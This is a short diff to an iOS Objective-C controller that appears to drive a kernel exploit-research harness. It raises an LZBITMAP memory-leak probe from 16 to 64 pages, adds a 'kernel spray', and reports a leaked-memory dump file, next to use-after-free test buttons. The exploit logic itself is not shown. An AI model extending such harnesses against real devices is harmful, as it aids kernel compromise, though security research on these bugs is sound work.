@@ -264,12 +264,12 @@
     self.uafButton.enabled = NO;
     self.uafDetectButton.enabled = NO;
     self.openProbeButton.enabled = NO;
-    self.statusLabel.text = @"running LZBITMAP leak (16 pages)...";
+    self.statusLabel.text = @"running LZBITMAP leak (64 pages + kernel spray)...";
 
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-        int r = run_lzbitmap_probe(16);
+        int r = run_lzbitmap_probe(64);
         dispatch_async(dispatch_get_main_queue(), ^{
-            self.statusLabel.text = [NSString stringWithFormat:@"run_lzbitmap_probe(16) = %d\nleak: Documents/lzbitmap_leak.bin", r];
+            self.statusLabel.text = [NSString stringWithFormat:@"run_lzbitmap_probe(64) = %d\nleak: Documents/lzbitmap_leak.bin", r];
             self.safeButton.enabled = YES;
             self.targetedButton.enabled = YES;
             self.tileButton.enabled = YES;
